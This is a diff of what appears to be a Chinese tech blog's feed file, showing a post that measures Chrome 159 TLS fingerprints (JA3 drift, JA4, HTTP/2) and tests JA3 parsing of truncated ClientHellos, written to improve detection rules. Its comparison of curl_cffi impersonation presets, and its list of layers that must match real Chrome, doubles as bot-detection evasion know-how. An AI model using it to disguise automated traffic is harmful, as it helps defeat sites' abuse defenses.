+<p>此外  <code>impersonate=&quot;chrome&quot;</code>  的默认 UA 写的是 macOS 下的  <code>Chrome/154.0.0.0</code> ，与 Linux 环境以及 Chrome 159 的实际版本都不匹配；一旦核对  <code>sec-ch-ua-platform</code>  和  <code>Accept-Language</code> ，前后信息就会出现矛盾。</p>
+<h2 id="需要结合多层特征判断"><a class="anchor" href="#需要结合多层特征判断">#</a> 需要结合多层特征判断</h2>
+<p>综合这些结果，想让请求看起来接近真实 Chrome，需要同时满足 TLS 版本与 JA4、ALPN、HTTP/2 SETTINGS 与伪头顺序、UA 与 Client Hints 以及出口 TCP 栈这几层的一致性。单看某一层，curl_cffi 已经能做到完全一致；把各层放在一起比对，旧档位的 1516、只支持 h1 的 requests，以及  <code>m,s,a,p</code>  和  <code>3:100</code>  等差异就会暴露出来。</p>
+<p>边缘节点通常已经提供这些字段，例如 Cloudflare 的日志、Fastly 的  <code>tls.client.ja4</code>  以及 CloudFront 的  <code>CloudFront-Viewer-JA4-Fingerprint</code>  请求头。用它们和 UA、HTTP/2 指纹做交叉核对，比维护一份不断失效的 JA3 黑名单可靠得多。</p>
+<h2 id="复现脚本"><a class="anchor" href="#复现脚本">#</a> 复现脚本</h2>
+<p>收集 Chrome 六次握手的结果：</p>
+<figure class="highlight bash"><table><tr><td class="code"><pre><span class="line"><span class="keyword">for</span> i <span class="keyword">in</span> 1 2 3 4 5 6; <span class="keyword">do</span></span><br><span class="line">  google-chrome --headless=new --no-sandbox --disable-gpu \</span><br><span class="line">    --user-data-dir=/tmp/ja4-<span class="variable">$i</span> \</span><br><span class="line">    --proxy-server=http://127.0.0.1:7890 \</span><br><span class="line">    --dump-dom https://tls.peet.ws/api/all &gt; /tmp/ja4-<span class="variable">$i</span>.html</span><br><span class="line"><span class="keyword">done</span></span><br></pre></td></tr></table></figure>
+<p>从 HTML 的  <code>pre</code>  标签里提取 JSON，对比  <code>tls.ja4_hash</code>  和  <code>http2.akamai_fingerprint_hash</code> 。</p>
+<p>curl_cffi 对照脚本：</p>
+<figure class="highlight python"><table><tr><td class="code"><pre><span class="line"><span class="keyword">from</span> curl_cffi <span class="keyword">import</span> requests</span><br><span class="line"><span class="keyword">for</span> imp <span class="keyword">in</span> [<span class="string">&quot;chrome&quot;</span>, <span class="string">&quot;chrome136&quot;</span>, <span class="string">&quot;chrome131&quot;</span>, <span class="string">&quot;firefox&quot;</span>]:</span><br><span class="line">    r = requests.get(<span class="string">&quot;https://tls.peet.ws/api/all&quot;</span>, impersonate=imp,</span><br><span class="line">                     proxies=&#123;<span class="string">&quot;https&quot;</span>: <span class="string">&quot;http://127.0.0.1:7890&quot;</span>&#125;, timeout=<span class="number">20</span>)</span><br><span class="line">    d = r.json()</span><br><span class="line">    print(imp, d[<span class="string">&quot;tls&quot;</span>][<span class="string">&quot;ja4&quot;</span>], d[<span class="string">&quot;http2&quot;</span>][<span class="string">&quot;akamai_fingerprint_hash&quot;</span>])</span><br></pre></td></tr></table></figure>
+<p>整理后的测试数据示意图：</p>
+<p><img data-src="https://blog.wxl.pw/uploads/2026/12/1797970402444-kkgg7-ja4_layers_3hao.png?v=4" alt="JA3 漂移与 JA4 / HTTP2 跨层指纹实测" /></p>
+<h2 id="对日志与检测规则的建议"><a class="anchor" href="#对日志与检测规则的建议">#</a> 对日志与检测规则的建议</h2>
+<ul>
+<li><strong>补充日志字段</strong>：nginx 默认不记录 JA4，可以依赖 Cloudflare / Fastly 等边缘层透传的字段，也可以在 TLS 终结层解析 ClientHello 后按 FoxIO 规范自行计算。</li>
+<li><strong>浏览器升级回归</strong>：Chrome 大版本更新时， <code>tls.ja4</code>  的计数段和扩展哈希经常随之变化。将反射器返回的 JA4 存为基线，升级后跑一次对比即可提前发现差异。</li>
+<li><strong>避免单独依赖 JA3</strong>：同一台机器 6 次握手就会产生 6 个不同 JA3，拿它做黑名单容易误判；至少需要结合 JA4 三段、HTTP/2 指纹、UA 与 Client Hints 四个维度共同判断。</li>
+<li><strong>注意结果时效</strong>： <code>tls.peet.ws</code>  只能反映探测连接当时的 ClientHello，排查自家站点流量时应以边缘层日志中的实际记录为准。</li>
+</ul>
+<p>如果把规则设为字符串全等，黑名单里只存第 1 次握手的 JA3 时，在这 6 次握手里的命中率只有 1/6；就算把这 6 个值全部加进去，第 7 次握手顺序一变仍会产生新值。改用单条 JA4 或 HTTP/2 哈希后，这批样本的命中率都是 6/6。</p>
+<p><img data-src="https://blog.wxl.pw/uploads/2026/12/1797984892214-o614w-ja4_rule_hitrate_3hao.png?v=4" alt="同一批 6 次握手：单值 JA3 规则命中 1/6，JA4 与 HTTP/2 规则 6/6" /></p>
+<h2 id="mtu-1500-下只解析首个-tcp-段的结果"><a class="anchor" href="#mtu-1500-下只解析首个-tcp-段的结果">#</a> MTU 1500 下只解析首个 TCP 段的结果</h2>
+<p>除了 JA3 会随连接变化，被动解析器如果只抓取第一个 TCP 段，连完整的 ClientHello 都拿不到。</p>
+<p>测试方法是在本机创建一对 veth（MTU 1500），用  <code>--host-resolver-rules</code>  把 <span class="exturl" data-url="aHR0cDovL3Rscy5wZWV0Lndz">tls.peet.ws</span> 指向对端地址；对端只监听 443 端口，收完 ClientHello 后断开。Chrome 159 仍以  <code>--headless=new</code>  启动，握手包通过 AF_PACKET 在 veth 上抓原始 TCP 段。SYN 中的 MSS 为 1460，减去 12 B 的 TCP timestamp 选项后，每个 TCP 段的数据上限是 1448 B。</p>
+<p>抓到的 8 次握手里，ClientHello 长度分别为 1919 / 1951 / 2015 B（对应 4 / 3 / 1 次），全部超过 1460，因此都被拆成 2 个 TCP 段：首段固定 1448 B，第二段分别为 471 / 503 / 567 B。按 TCP 序号重组后，内容与服务端从 socket 读到的 8 份字节完全一致。</p>
+<p>以 2015 B 的那条样本为例（5 B record header + 2010 B record body，handshake 体长 2006）：</p>
+<ul>
+<li>完整 ClientHello 与两段重组：19 个扩展完整，JA3 为  <code>dd4c119312313ed87cf18153056a3ab3</code></li>
+<li>仅首段 1448 B，严格校验：报  <code>truncated TLS record: need 2010, have 1443</code> ，无法计算 JA3</li>
+<li>仅首段 1448 B，宽松解析：只读到 10 / 19 个扩展（第 10 个被截断），JA3 为  <code>340bf424b00db708053d6c7148f804bb</code></li>
+</ul>
+<p>完整流和两段重组的结果都是  <code>dd4c1193…</code> ，而仅取首段的宽松解析会输出  <code>340bf424…</code> 。严格解析器会直接报错，宽松解析器则会产生一个格式合法但完全错误的哈希。</p>
+<p>用于复算的脚本如下（ <code>python3 ja3.py hello.bin</code>  或  <code>python3 ja3.py hello.bin 1448</code> ， <code>hello.bin</code>  为 TLS record 流）：</p>
+<figure class="highlight python"><table><tr><td class="code"><pre><span class="line"><span class="keyword">import</span> sys, struct, hashlib</span><br><span class="line"></span><br><span class="line"><span class="function"><span class="keyword">def</span> <span class="title">grease</span>(<span class="params">x</span>):</span></span><br><span class="line">    <span class="keyword">return</span> (x &amp; <span class="number">0x0f0f</span>) == <span class="number">0x0a0a</span></span><br><span class="line"></span><br><span class="line"><span class="function"><span class="keyword">def</span> <span class="title">ja3</span>(<span class="params">stream, strict=True</span>):</span></span><br><span class="line">    <span class="comment"># 1) 把各 TLS record 里的 handshake body 串起来</span></span><br><span class="line">    hs, off = <span class="string">b&#x27;&#x27;</span>, <span class="number">0</span></span><br><span class="line">    <span class="keyword">while</span> off + <span class="number">5</span> &lt;= len(stream):</span><br><span class="line">        ln = struct.unpack(<span class="string">&#x27;!H&#x27;</span>, stream[off+<span class="number">3</span>:off+<span class="number">5</span>])[<span class="number">0</span>]</span><br><span class="line">        <span class="keyword">if</span> off + <span class="number">5</span> + ln &gt; len(stream):</span><br><span class="line">            <span class="keyword">if</span> strict:</span><br><span class="line">                <span class="keyword">raise</span> ValueError(<span class="string">f&#x27;truncated TLS record: need <span class="subst">&#123;ln&#125;</span>, have <span class="subst">&#123;len(stream)-off<span class="number">-5</span>&#125;</span>&#x27;</span>)</span><br><span class="line">            hs += stream[off+<span class="number">5</span>:]; <span class="keyword">break</span></span><br><span class="line">        hs += stream[off+<span class="number">5</span>:off+<span class="number">5</span>+ln]; off += <span class="number">5</span> + ln</span><br><span class="line">    <span class="comment"># 2) ClientHello 的定长字段</span></span><br><span class="line">    b, p = hs[<span class="number">4</span>:], <span class="number">2</span> + <span class="number">32</span></span><br><span class="line">    p += <span class="number">1</span> + b[p]                                   <span class="comment"># session id</span></span><br><span class="line">    csl = struct.unpack(<span class="string">&#x27;!H&#x27;</span>, b[p:p+<span class="number">2</span>])[<span class="number">0</span>]; p += <span class="number">2</span></span><br><span class="line">    ciphers = struct.unpack(<span class="string">f&#x27;!<span class="subst">&#123;csl//<span class="number">2</span>&#125;</span>H&#x27;</span>, b[p:p+csl]); p += csl</span><br><span class="line">    p += <span class="number">1</span> + b[p]                                   <span class="comment"># compression methods</span></span><br><span class="line">    el = struct.unpack(<span class="string">&#x27;!H&#x27;</span>, b[p:p+<span class="number">2</span>])[<span class="number">0</span>]; p += <span class="number">2</span></span><br><span class="line">    end, exts = p + el, []</span><br><span class="line">    <span class="keyword">while</span> p + <span class="number">4</span> &lt;= min(end, len(b)):</span><br><span class="line">        t, l = struct.unpack(<span class="string">&#x27;!H&#x27;</span>, b[p:p+<span class="number">2</span>])[<span class="number">0</span>], struct.unpack(<span class="string">&#x27;!H&#x27;</span>, b[p+<span class="number">2</span>:p+<span class="number">4</span>])[<span class="number">0</span>]</span><br><span class="line">        exts.append((t, b[p+<span class="number">4</span>:p+<span class="number">4</span>+l])); p += <span class="number">4</span> + l</span><br><span class="line">    curves, fmts = [], []</span><br><span class="line">    <span class="keyword">for</span> t, body <span class="keyword">in</span> exts:</span><br><span class="line">        <span class="keyword">if</span> t == <span class="number">10</span> <span class="keyword">and</span> len(body) &gt;= <span class="number">2</span>:</span><br><span class="line">            nb = struct.unpack(<span class="string">&#x27;!H&#x27;</span>, body[:<span class="number">2</span>])[<span class="number">0</span>]</span><br><span class="line">            <span class="keyword">if</span> len(body) &gt;= <span class="number">2</span> + nb:</span><br><span class="line">                curves = [x <span class="keyword">for</span> x <span class="keyword">in</span> struct.unpack(<span class="string">f&#x27;!<span class="subst">&#123;nb//<span class="number">2</span>&#125;</span>H&#x27;</span>, body[<span class="number">2</span>:<span class="number">2</span>+nb]) <span class="keyword">if</span> <span class="keyword">not</span> grease(x)]</span><br><span class="line">        <span class="keyword">elif</span> t == <span class="number">11</span> <span class="keyword">and</span> body:</span><br><span class="line">            fmts = list(body[<span class="number">1</span>:<span class="number">1</span>+body[<span class="number">0</span>]])</span><br><span class="line">    s = (<span class="string">f&quot;771,&quot;</span> + <span class="string">&quot;-&quot;</span>.join(str(c) <span class="keyword">for</span> c <span class="keyword">in</span> ciphers <span class="keyword">if</span> <span class="keyword">not</span> grease(c)) + <span class="string">&quot;,&quot;</span></span><br><span class="line">         + <span class="string">&quot;-&quot;</span>.join(str(t) <span class="keyword">for</span> t, _ <span class="keyword">in</span> exts <span class="keyword">if</span> <span class="keyword">not</span> grease(t)) + <span class="string">&quot;,&quot;</span></span><br><span class="line">         + <span class="string">&quot;-&quot;</span>.join(map(str, curves)) + <span class="string">&quot;,&quot;</span> + <span class="string">&quot;-&quot;</span>.join(map(str, fmts)))</span><br><span class="line">    <span class="keyword">return</span> hashlib.md5(s.encode()).hexdigest(), s</span><br><span class="line"></span><br><span class="line"><span class="keyword">if</span> __name__ == <span class="string">&#x27;__main__&#x27;</span>:</span><br><span class="line">    raw = open(sys.argv[<span class="number">1</span>], <span class="string">&#x27;rb&#x27;</span>).read()</span><br><span class="line">    cut = int(sys.argv[<span class="number">2</span>]) <span class="keyword">if</span> len(sys.argv) &gt; <span class="number">2</span> <span class="keyword">else</span> len(raw)</span><br><span class="line">    <span class="keyword">try</span>:</span><br><span class="line">        print(ja3(raw[:cut], strict=<span class="literal">True</span>)[<span class="number">0</span>])</span><br><span class="line">    <span class="keyword">except</span> Exception <span class="keyword">as</span> e:</span><br><span class="line">        print(<span class="string">&#x27;ERR&#x27;</span>, e)</span><br><span class="line">        print(<span class="string">&#x27;lenient&#x27;</span>, ja3(raw[:cut], strict=<span class="literal">False</span>)[<span class="number">0</span>])</span><br></pre></td></tr></table></figure>
+<p><img data-src="https://blog.wxl.pw/uploads/2026/12/1797985821651-clc0i-ja4_mss_split_3hao.png?v=2" alt="ClientHello 2015 B 在 MTU 1500 链路上被拆成 1448+567 两段" /></p>
+<p>可见只解析首段会直接丢掉近一半扩展，严格模式报错，宽松模式则算出错误哈希；即便做好了 TCP 流重组，Chrome 110+ 的扩展随机化也会让 JA3 在每次连接时变化。基于 ClientHello 做识别，先要正确完成 TCP 流重组，再结合 JA4、HTTP/2 以及应用层信息综合比对。</p>
+<p>以上测试均在公开反射器和本地 veth 环境中完成，未涉及任何业务站点的风控策略。</p>
+]]></content>
+      <categories>
+        <category>计算机科学</category>
+      </categories>
+      <tags>
+        <tag>TLS指纹</tag>
+        <tag>JA4</tag>
+        <tag>JA3</tag>
+        <tag>HTTP/2</tag>
+        <tag>指纹识别</tag>
+      </tags>
+  </entry>
+  <entry>
     <title>HAProxy 3.5 编码超长 serial 触发堆溢出，CVE-2026-159626 源码与阈值分析</title>
     <url>/2026/12/25/haproxy-ocsp-client-cert-heap-overflow-cve-2026-159626/</url>
     <content><![CDATA[<h2 id="问题概述"><a class="anchor" href="#问题概述">#</a> 问题概述</h2>
@@ -2445,98 +2568,6 @@
         <tag>OCSP</tag>
         <tag>堆溢出</tag>
         <tag>ASan</tag>
-      </tags>
-  </entry>
-  <entry>
-    <title>Chrome 159 下 JA3 漂移、JA4 对照与 TCP 首段截断测试</title>
-    <url>/2026/12/22/ja3-drift-ja4-http2-cross-layer-fingerprint/</url>
-    <content><![CDATA[<h2 id="同一台-chrome6-次握手给出-6-个-ja3"><a class="anchor" href="#同一台-chrome6-次握手给出-6-个-ja3">#</a> 同一台 Chrome，6 次握手给出 6 个 JA3</h2>
-<p>最近用 <span class="exturl" data-url="aHR0cDovL3Rscy5wZWV0Lndz">tls.peet.ws</span> 的  <code>/api/all</code>  检查客户端指纹时，遇到一个典型现象：同一台 Chrome 159 连续访问 6 次， <code>tls.ja3_hash</code>  返回了 6 个完全不同的 MD5，而  <code>tls.ja4</code>  六次都是  <code>t13d1517h2_8daaf6152771_cb7bf5808d99</code> 。如果检测规则还把 JA3 当成固定黑名单，实际上是在拿一个每次连接都会变化的哈希值识别客户端。</p>
-<a id="more"></a>
-<!-- more -->
-<h2 id="ja3-为什么会漂移"><a class="anchor" href="#ja3-为什么会漂移">#</a> JA3 为什么会漂移</h2>
-<p>JA3 的计算方式是  <code>MD5(SSLVersion,Cipher,SSLExtension,EllipticCurve,EllipticCurvePointFormat)</code> ，这些字段按 ClientHello 中出现的顺序拼接后再求哈希。Chrome 从 110 版本开始会随机打乱 TLS 扩展顺序，GREASE 值也每次随机生成，所以即便版本、机器和网络环境完全相同，每条连接的 JA3 仍然不一样。</p>
-<p>测试环境为 Chrome 159.0.8154.112（Linux x86_64， <code>--headless=new</code> ），经本地 HTTP 代理访问  <code>tls.peet.ws/api/all</code>  六次，得到：</p>
-<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">75a770b307c5dff5aec67210e3f0fcc3</span><br><span class="line">fb893e1aa1b5b17c703e04441f7549e1</span><br><span class="line">870d2fad6dc1d8ec38ccb6ce45269f9a</span><br><span class="line">deb36c11a7ba4182ce93e1b302b781f4</span><br><span class="line">50851e02dfae09b021fb0dd72eee8ee0</span><br><span class="line">c22895f45122033f2a27983f4591b67d</span><br></pre></td></tr></table></figure>
-<p>6 个哈希，6 个不同。同一批样本里  <code>tls.ja4</code>  全是  <code>t13d1517h2_8daaf6152771_cb7bf5808d99</code> ， <code>http2.akamai_fingerprint_hash</code>  全是  <code>52d84b11737d980aef856699f885ca86</code> 。</p>
-<p><img data-src="https://blog.wxl.pw/uploads/2026/12/1797984888098-y60rp-ja4_drift_3hao.png?v=4" alt="同一台 Chrome 159 六次握手：JA3 6/6 互不相同，JA4 与 HTTP/2 6/6 相同" /></p>
-<p>JA4 是 FoxIO 提出的 JA4+ TLS 客户端指纹，格式分三段： <code>t13d1517h2</code>  中 t 表示 TCP、13 表示 TLS 1.3、d 表示携带 SNI、15 是 cipher 数量、17 是 extension 数量、h2 是 ALPN；后两段分别是 cipher 列表哈希和扩展哈希（排序后计算，并剔除 GREASE、SNI 和 ALPN）。排序消除了扩展洗牌的影响，因此结果保持稳定。</p>
-<div class="note info">
-<p>这次 ClientHello 实际包含 16 个 cipher 条目（含 GREASE）和 19 个 extension（含 GREASE、SNI、ALPN），去掉这些项后 JA4 计数段为 1517。计数段本身也能反映版本差异，下面 curl_cffi 的 chrome136 预设仍是 1516。</p>
-</div>
-<h2 id="四组客户端与网络对照"><a class="anchor" href="#四组客户端与网络对照">#</a> 四组客户端与网络对照</h2>
-<h3 id="不同客户端的-ja4-与-alpn"><a class="anchor" href="#不同客户端的-ja4-与-alpn">#</a> 不同客户端的 JA4 与 ALPN</h3>
-<p>同一接口下四个客户端的结果如下：</p>
-<ul>
-<li>Chrome 159：JA4  <code>t13d1517h2_8daaf6152771_cb7bf5808d99</code> ；HTTP/2  <code>1:65536;2:0;4:6291456;6:262144|15663105|0|m,a,s,p</code></li>
-<li>curl 8.14.1（OpenSSL 3.5.7）：JA4  <code>t13d3013h2_1d37bd780c83_8537cf56674e</code> ；HTTP/2  <code>3:100;4:65536;2:0|1048510465|0|m,s,a,p</code></li>
-<li>Python requests 2.32.3：JA4  <code>t13d3013h1_1d37bd780c83_8537cf56674e</code> ；没有 HTTP/2 这一段（ALPN 只给了 http/1.1）</li>
-<li>curl_cffi 0.17.1  <code>impersonate=&quot;chrome&quot;</code> ：JA4  <code>t13d1517h2_8daaf6152771_cb7bf5808d99</code> ；HTTP/2 与 Chrome 逐字一致</li>
-</ul>
-<p>curl 和 requests 的 JA4 后两段哈希完全相同（ <code>1d37bd780c83</code>  /  <code>8537cf56674e</code> ），因为它们共用同一套 Debian 的 OpenSSL 3.5.7，cipher 与扩展集合一致，区别仅在于 ALPN 是  <code>h2</code>  还是  <code>h1</code> 。只比对哈希前缀看不出这一层差异。</p>
-<h3 id="http2-settings-与伪头顺序"><a class="anchor" href="#http2-settings-与伪头顺序">#</a> HTTP/2 SETTINGS 与伪头顺序</h3>
-<p>Akamai 的 HTTP/2 指纹取决于建连后的几类帧：SETTINGS 键值、WINDOW_UPDATE 增量、流优先级以及伪头顺序。Chrome 159 的结果是  <code>1:65536;2:0;4:6291456;6:262144|15663105|0|m,a,s,p</code> （:method, :authority, :scheme, :path），而使用 nghttp2 的 curl 是  <code>3:100;4:65536;2:0|1048510465|0|m,s,a,p</code> ，settings 项和伪头顺序都不相同。</p>
-<h3 id="直连与走代理的结果一致"><a class="anchor" href="#直连与走代理的结果一致">#</a> 直连与走代理的结果一致</h3>
-<p>改用直连模式请求两次后， <code>tls.ja4</code>  和 HTTP/2 哈希与走代理时完全一致。ClientHello 由 Chrome 进程内的 BoringSSL 生成，HTTP 代理处理 CONNECT 隧道后只负责转发 TLS 字节流，握手本身不经过代理的 TLS 栈。</p>
-<div class="note warning">
-<p>测试时第一次直连看到的出口仍是代理地址。Debian 下的 Chrome 会读取 shell 中的  <code>https_proxy</code>  环境变量，需要通过  <code>env -u https_proxy -u http_proxy -u all_proxy ...</code>  并加上  <code>--no-proxy-server</code>  才会真正直连。此外反射器的  <code>tcpip</code>  字段会记录 SYN 参数（MSS、window_scale、TTL 等），走代理时这部分反映的是出口机器的 TCP 协议栈，应用层请求头无法改变它。</p>
-</div>
-<h3 id="curl_cffi-不同预设档位的差异"><a class="anchor" href="#curl_cffi-不同预设档位的差异">#</a> curl_cffi 不同预设档位的差异</h3>
-<p>curl_cffi 0.17.1 的  <code>chrome</code>  档位已经与 Chrome 159 的 JA4、HTTP/2 指纹及  <code>m,a,s,p</code>  伪头顺序完全一致。对比其他预设档位：</p>
-<ul>
-<li><code>chrome136</code>  →  <code>t13d1516h2_8daaf6152771_d8a2da3f94cd</code></li>
-<li><code>chrome131</code>  /  <code>chrome124</code>  →  <code>t13d1516h2_8daaf6152771_02713d6af862</code></li>
-<li><code>firefox</code>  →  <code>t13d1517h2_8daaf6152771_3cbfd9057e0d</code></li>
-<li><code>safari</code>  →  <code>t13d2013h2_a09f3c656075_7f0f34a4126d</code></li>
-</ul>
-<p>这里有两个细节。第一，Chrome 136 预设仍是 1516（16 个扩展），Chrome 159 已变成 1517（17 个扩展），扩展哈希也从  <code>d8a2da3f94cd</code>  变为  <code>cb7bf5808d99</code> ，继续沿用旧档位会直接暴露版本滞后。第二，Chrome 与 Firefox 的 cipher 列表哈希都是  <code>8daaf6152771</code> ，必须结合第三段扩展哈希才能区分，只看前两段容易误判。</p>
-<p>此外  <code>impersonate=&quot;chrome&quot;</code>  的默认 UA 写的是 macOS 下的  <code>Chrome/154.0.0.0</code> ，与 Linux 环境以及 Chrome 159 的实际版本都不匹配；一旦核对  <code>sec-ch-ua-platform</code>  和  <code>Accept-Language</code> ，前后信息就会出现矛盾。</p>
-<h2 id="需要结合多层特征判断"><a class="anchor" href="#需要结合多层特征判断">#</a> 需要结合多层特征判断</h2>
-<p>综合这些结果，想让请求看起来接近真实 Chrome，需要同时满足 TLS 版本与 JA4、ALPN、HTTP/2 SETTINGS 与伪头顺序、UA 与 Client Hints 以及出口 TCP 栈这几层的一致性。单看某一层，curl_cffi 已经能做到完全一致；把各层放在一起比对，旧档位的 1516、只支持 h1 的 requests，以及  <code>m,s,a,p</code>  和  <code>3:100</code>  等差异就会暴露出来。</p>
-<p>边缘节点通常已经提供这些字段，例如 Cloudflare 的日志、Fastly 的  <code>tls.client.ja4</code>  以及 CloudFront 的  <code>CloudFront-Viewer-JA4-Fingerprint</code>  请求头。用它们和 UA、HTTP/2 指纹做交叉核对，比维护一份不断失效的 JA3 黑名单可靠得多。</p>
-<h2 id="复现脚本"><a class="anchor" href="#复现脚本">#</a> 复现脚本</h2>
-<p>收集 Chrome 六次握手的结果：</p>
-<figure class="highlight bash"><table><tr><td class="code"><pre><span class="line"><span class="keyword">for</span> i <span class="keyword">in</span> 1 2 3 4 5 6; <span class="keyword">do</span></span><br><span class="line">  google-chrome --headless=new --no-sandbox --disable-gpu \</span><br><span class="line">    --user-data-dir=/tmp/ja4-<span class="variable">$i</span> \</span><br><span class="line">    --proxy-server=http://127.0.0.1:7890 \</span><br><span class="line">    --dump-dom https://tls.peet.ws/api/all &gt; /tmp/ja4-<span class="variable">$i</span>.html</span><br><span class="line"><span class="keyword">done</span></span><br></pre></td></tr></table></figure>
-<p>从 HTML 的  <code>pre</code>  标签里提取 JSON，对比  <code>tls.ja4_hash</code>  和  <code>http2.akamai_fingerprint_hash</code> 。</p>
-<p>curl_cffi 对照脚本：</p>
-<figure class="highlight python"><table><tr><td class="code"><pre><span class="line"><span class="keyword">from</span> curl_cffi <span class="keyword">import</span> requests</span><br><span class="line"><span class="keyword">for</span> imp <span class="keyword">in</span> [<span class="string">&quot;chrome&quot;</span>, <span class="string">&quot;chrome136&quot;</span>, <span class="string">&quot;chrome131&quot;</span>, <span class="string">&quot;firefox&quot;</span>]:</span><br><span class="line">    r = requests.get(<span class="string">&quot;https://tls.peet.ws/api/all&quot;</span>, impersonate=imp,</span><br><span class="line">                     proxies=&#123;<span class="string">&quot;https&quot;</span>: <span class="string">&quot;http://127.0.0.1:7890&quot;</span>&#125;, timeout=<span class="number">20</span>)</span><br><span class="line">    d = r.json()</span><br><span class="line">    print(imp, d[<span class="string">&quot;tls&quot;</span>][<span class="string">&quot;ja4&quot;</span>], d[<span class="string">&quot;http2&quot;</span>][<span class="string">&quot;akamai_fingerprint_hash&quot;</span>])</span><br></pre></td></tr></table></figure>
-<p>整理后的测试数据示意图：</p>
-<p><img data-src="https://blog.wxl.pw/uploads/2026/12/1797970402444-kkgg7-ja4_layers_3hao.png?v=4" alt="JA3 漂移与 JA4 / HTTP2 跨层指纹实测" /></p>
-<h2 id="对日志与检测规则的建议"><a class="anchor" href="#对日志与检测规则的建议">#</a> 对日志与检测规则的建议</h2>
-<ul>
-<li><strong>补充日志字段</strong>：nginx 默认不记录 JA4，可以依赖 Cloudflare / Fastly 等边缘层透传的字段，也可以在 TLS 终结层解析 ClientHello 后按 FoxIO 规范自行计算。</li>
-<li><strong>浏览器升级回归</strong>：Chrome 大版本更新时， <code>tls.ja4</code>  的计数段和扩展哈希经常随之变化。将反射器返回的 JA4 存为基线，升级后跑一次对比即可提前发现差异。</li>
-<li><strong>避免单独依赖 JA3</strong>：同一台机器 6 次握手就会产生 6 个不同 JA3，拿它做黑名单容易误判；至少需要结合 JA4 三段、HTTP/2 指纹、UA 与 Client Hints 四个维度共同判断。</li>
-<li><strong>注意结果时效</strong>： <code>tls.peet.ws</code>  只能反映探测连接当时的 ClientHello，排查自家站点流量时应以边缘层日志中的实际记录为准。</li>
-</ul>
-<p>如果把规则设为字符串全等，黑名单里只存第 1 次握手的 JA3 时，在这 6 次握手里的命中率只有 1/6；就算把这 6 个值全部加进去，第 7 次握手顺序一变仍会产生新值。改用单条 JA4 或 HTTP/2 哈希后，这批样本的命中率都是 6/6。</p>
-<p><img data-src="https://blog.wxl.pw/uploads/2026/12/1797984892214-o614w-ja4_rule_hitrate_3hao.png?v=4" alt="同一批 6 次握手：单值 JA3 规则命中 1/6，JA4 与 HTTP/2 规则 6/6" /></p>
-<h2 id="mtu-1500-下只解析首个-tcp-段的结果"><a class="anchor" href="#mtu-1500-下只解析首个-tcp-段的结果">#</a> MTU 1500 下只解析首个 TCP 段的结果</h2>
-<p>除了 JA3 会随连接变化，被动解析器如果只抓取第一个 TCP 段，连完整的 ClientHello 都拿不到。</p>
-<p>测试方法是在本机创建一对 veth（MTU 1500），用  <code>--host-resolver-rules</code>  把 <span class="exturl" data-url="aHR0cDovL3Rscy5wZWV0Lndz">tls.peet.ws</span> 指向对端地址；对端只监听 443 端口，收完 ClientHello 后断开。Chrome 159 仍以  <code>--headless=new</code>  启动，握手包通过 AF_PACKET 在 veth 上抓原始 TCP 段。SYN 中的 MSS 为 1460，减去 12 B 的 TCP timestamp 选项后，每个 TCP 段的数据上限是 1448 B。</p>
-<p>抓到的 8 次握手里，ClientHello 长度分别为 1919 / 1951 / 2015 B（对应 4 / 3 / 1 次），全部超过 1460，因此都被拆成 2 个 TCP 段：首段固定 1448 B，第二段分别为 471 / 503 / 567 B。按 TCP 序号重组后，内容与服务端从 socket 读到的 8 份字节完全一致。</p>
-<p>以 2015 B 的那条样本为例（5 B record header + 2010 B record body，handshake 体长 2006）：</p>
-<ul>
-<li>完整 ClientHello 与两段重组：19 个扩展完整，JA3 为  <code>dd4c119312313ed87cf18153056a3ab3</code></li>
-<li>仅首段 1448 B，严格校验：报  <code>truncated TLS record: need 2010, have 1443</code> ，无法计算 JA3</li>
-<li>仅首段 1448 B，宽松解析：只读到 10 / 19 个扩展（第 10 个被截断），JA3 为  <code>340bf424b00db708053d6c7148f804bb</code></li>
-</ul>
-<p>完整流和两段重组的结果都是  <code>dd4c1193…</code> ，而仅取首段的宽松解析会输出  <code>340bf424…</code> 。严格解析器会直接报错，宽松解析器则会产生一个格式合法但完全错误的哈希。</p>
-<p>用于复算的脚本如下（ <code>python3 ja3.py hello.bin</code>  或  <code>python3 ja3.py hello.bin 1448</code> ， <code>hello.bin</code>  为 TLS record 流）：</p>
-<figure class="highlight python"><table><tr><td class="code"><pre><span class="line"><span class="keyword">import</span> sys, struct, hashlib</span><br><span class="line"></span><br><span class="line"><span class="function"><span class="keyword">def</span> <span class="title">grease</span>(<span class="params">x</span>):</span></span><br><span class="line">    <span class="keyword">return</span> (x &amp; <span class="number">0x0f0f</span>) == <span class="number">0x0a0a</span></span><br><span class="line"></span><br><span class="line"><span class="function"><span class="keyword">def</span> <span class="title">ja3</span>(<span class="params">stream, strict=True</span>):</span></span><br><span class="line">    <span class="comment"># 1) 把各 TLS record 里的 handshake body 串起来</span></span><br><span class="line">    hs, off = <span class="string">b&#x27;&#x27;</span>, <span class="number">0</span></span><br><span class="line">    <span class="keyword">while</span> off + <span class="number">5</span> &lt;= len(stream):</span><br><span class="line">        ln = struct.unpack(<span class="string">&#x27;!H&#x27;</span>, stream[off+<span class="number">3</span>:off+<span class="number">5</span>])[<span class="number">0</span>]</span><br><span class="line">        <span class="keyword">if</span> off + <span class="number">5</span> + ln &gt; len(stream):</span><br><span class="line">            <span class="keyword">if</span> strict:</span><br><span class="line">                <span class="keyword">raise</span> ValueError(<span class="string">f&#x27;truncated TLS record: need <span class="subst">&#123;ln&#125;</span>, have <span class="subst">&#123;len(stream)-off<span class="number">-5</span>&#125;</span>&#x27;</span>)</span><br><span class="line">            hs += stream[off+<span class="number">5</span>:]; <span class="keyword">break</span></span><br><span class="line">        hs += stream[off+<span class="number">5</span>:off+<span class="number">5</span>+ln]; off += <span class="number">5</span> + ln</span><br><span class="line">    <span class="comment"># 2) ClientHello 的定长字段</span></span><br><span class="line">    b, p = hs[<span class="number">4</span>:], <span class="number">2</span> + <span class="number">32</span></span><br><span class="line">    p += <span class="number">1</span> + b[p]                                   <span class="comment"># session id</span></span><br><span class="line">    csl = struct.unpack(<span class="string">&#x27;!H&#x27;</span>, b[p:p+<span class="number">2</span>])[<span class="number">0</span>]; p += <span class="number">2</span></span><br><span class="line">    ciphers = struct.unpack(<span class="string">f&#x27;!<span class="subst">&#123;csl//<span class="number">2</span>&#125;</span>H&#x27;</span>, b[p:p+csl]); p += csl</span><br><span class="line">    p += <span class="number">1</span> + b[p]                                   <span class="comment"># compression methods</span></span><br><span class="line">    el = struct.unpack(<span class="string">&#x27;!H&#x27;</span>, b[p:p+<span class="number">2</span>])[<span 